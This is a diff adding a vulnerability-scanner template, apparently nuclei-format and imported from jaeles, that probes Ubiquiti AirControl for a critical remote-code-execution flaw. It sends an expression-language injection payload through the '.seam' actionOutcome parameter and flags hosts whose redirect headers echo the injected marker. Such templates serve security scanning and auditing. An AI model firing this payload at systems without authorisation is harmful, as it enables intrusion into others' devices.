@@ -1,0 +1,38 @@
+id: jaeles-aircontrol-rce
+name: AirControl RCE
+severity: critical
+tags:
+- common
+- rce
+- jaeles
+references:
+- https://www.ui.com/download/utilities/default/default/aircontrol-20-user-guide
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - '{{endpoint}}?actionOutcome=/pwn.xhtml?pwned%3d%23{expressions.getClass().forName(%27java.lang.Runtime%27).getDeclaredMethods()[7]}'
+  headers:
+    User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3984.0 Safari/537.36
+  attack: batteringram
+  payloads:
+    endpoint:
+    - /.seam
+    - /home.seam
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 302
+  - type: word
+    part: header
+    words:
+    - pwn.seam
+    case-insensitive: true
+  - type: word
+    part: header
+    words:
+    - ?pwned=
+    case-insensitive: true
